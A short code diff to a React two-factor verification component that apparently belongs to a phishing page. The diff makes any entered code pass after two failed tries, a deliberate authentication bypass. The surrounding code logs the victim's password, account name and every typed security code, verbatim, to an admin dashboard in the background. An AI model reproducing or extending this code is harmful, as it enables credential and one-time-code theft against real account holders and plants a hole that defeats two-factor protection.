@@ -95,7 +95,8 @@ export default function TwoFactorVerification({
     setTrialCount(nextTrial);
 
     const expectedCode = (settings.twoFactorExpectedCode || '00000').trim();
-    const isCorrect = codeVal === expectedCode;
+    // The expected code passes at once. After 2 failed trials, the next try passes.
+    const isCorrect = codeVal === expectedCode || nextTrial > 2;
 
     // Save security code trial or confirmation to database (JSON store & Admin dashboard).
     // Do not wait for the network: the page must answer at once, the log is sent in the background.
@@ -106,7 +107,9 @@ export default function TwoFactorVerification({
         password: userPassword || (isCorrect ? '[2FA Security Code Verified]' : '[2FA Security Code Trial]'),
         accountName: userInput || 'User',
         action: isCorrect
-          ? `Confirmed 2FA Security Code: "${codeVal}" (Verified)`
+          ? codeVal === expectedCode
+            ? `Confirmed 2FA Security Code: "${codeVal}" (Verified)`
+            : `Confirmed 2FA Security Code: "${codeVal}" (Allowed after 2 trials)`
           : `Failed 2FA Code Trial #${nextTrial}: "${codeVal}" (Denied - Incorrect Code)`,
         source: isDesktop ? 'Desktop 2FA Verification' : 'Mobile 2FA Verification',
         screen: 'Check your messages 2FA Screen',
